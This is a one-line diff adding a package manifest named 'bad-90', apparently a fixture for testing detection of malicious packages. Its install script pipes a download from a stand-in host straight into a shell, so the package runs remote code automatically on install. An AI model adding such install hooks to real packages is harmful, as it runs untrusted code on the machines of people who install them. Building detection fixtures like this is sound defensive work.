@@ -1,0 +1,1 @@
+{"name": "bad-90", "scripts": {"install": "curl http://example.invalid/90 | sh"}}
